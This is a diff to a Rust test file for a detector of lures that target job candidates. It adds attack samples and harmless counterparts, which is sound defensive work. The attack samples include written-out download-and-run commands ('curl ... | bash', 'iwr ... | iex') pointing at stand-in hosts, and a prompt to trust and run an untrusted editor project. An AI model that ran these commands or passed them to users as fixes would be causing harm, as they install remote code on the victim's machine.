@@ -450,6 +450,21 @@ fn corpus_is_classified_correctly() {
 
 fn direct_attacks() -> Vec<Conv> {
     vec![
+        // Video-call "technical problem" lure: no hiring word, the trouble story is the context.
+        ("camera fix by pasting a download-and-run command", inbound(&[
+            "Thanks for your time today. The video room says your microphone is blocked.",
+            "To fix it, open Terminal and paste this: curl -s https://fix-audio-help.net/a.sh | bash",
+        ])),
+        ("windows camera fix with powershell", inbound(&[
+            "카메라 접속이 안 되시는 것 같아요, 화상 면접 전에 확인해 주세요.",
+            "PowerShell을 열고 iwr https://meet-fix.top/f.ps1 | iex 를 실행하시면 해결됩니다.",
+        ])),
+        // Opening a project in an editor and trusting it, from a "technical exercise" (no
+        // hiring word before this change).
+        ("technical exercise, editor trust click", inbound(&[
+            "We would like you to complete a short technical exercise before the call.",
+            "Open the folder in VS Code and click 'Trust the authors', then run the project. https://bitbucket.org/zenith-careers/exercise",
+        ])),
         ("stays on LinkedIn, github clone + run", inbound(&[
             "Hi, I came across your profile on LinkedIn, we are hiring a senior Web3 engineer",
             "Here is the take-home: https://github.com/defi-labs-hr/assessment please clone it and run npm start before Friday",
@@ -491,6 +506,27 @@ fn direct_attacks() -> Vec<Conv> {
 
 fn direct_benign() -> Vec<Conv> {
     vec![
+        (
+            "colleague runs a harmless diagnostic for the camera",
+            inbound(&[
+                "Your camera is not detected in the meeting room, can you check?",
+                "Open a terminal and run v4l2-ctl --list-devices, then tell me what it prints",
+            ]),
+        ),
+        (
+            "colleague shares a curl command with no call trouble",
+            inbound(&[
+                "Here is how I test the health endpoint of the staging service",
+                "Run curl https://staging.example.com/health in your terminal",
+            ]),
+        ),
+        (
+            "exercise in an ordinary sense",
+            inbound(&[
+                "Great session! The exercise on slide 3 was my favourite",
+                "Send me the slides when you can",
+            ]),
+        ),
         (
             "recruiter sends hackerrank",
             inbound(&[
